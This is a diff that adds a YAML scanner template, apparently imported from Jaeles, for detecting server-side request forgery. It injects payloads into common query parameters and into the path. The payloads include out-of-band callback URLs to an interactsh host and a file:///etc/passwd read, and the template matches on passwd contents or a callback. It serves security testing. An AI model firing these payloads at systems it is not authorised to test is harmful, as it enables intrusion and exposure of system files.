@@ -1,0 +1,40 @@
+id: jaeles-ssrf
+name: SSRF
+author: '@GochaOqradze'
+severity: high
+tags:
+- common
+- ssrf
+- jaeles
+info:
+  imported-from: jaeles
+  limitations: Jaeles also puts the payload in form bodies; Phantom does that for JSON bodies seen in traffic.
+requests:
+- method: GET
+  path:
+  - /?id={{payload}}
+  - /?q={{payload}}
+  - /?url={{payload}}
+  - /?page={{payload}}
+  - /?file={{payload}}
+  - /?path={{payload}}
+  - /?search={{payload}}
+  - /?redirect={{payload}}
+  - /?next={{payload}}
+  - /?lang={{payload}}
+  - /{{payload}}
+  attack: batteringram
+  payloads:
+    payload:
+    - http://{{interactsh-url}}/{{BaseURL}}
+    - https://{{interactsh-url}}/{{BaseURL}}
+    - file:///etc/passwd
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - regex("(?m-s:root:[x*]:0:0:)", body)
+  - type: dsl
+    dsl:
+    - contains(interactsh_protocol, "http")
